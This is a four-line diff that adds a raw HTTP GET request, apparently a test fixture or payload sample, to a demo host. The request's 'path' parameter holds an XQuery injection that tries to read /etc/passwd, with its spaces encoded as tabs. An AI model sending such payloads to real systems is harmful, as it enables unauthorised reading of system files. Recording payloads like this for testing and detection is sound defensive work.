@@ -1,0 +1,4 @@
+GET /a?path=for%09$u%09in%09doc('/etc/passwd')%09return%09$u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
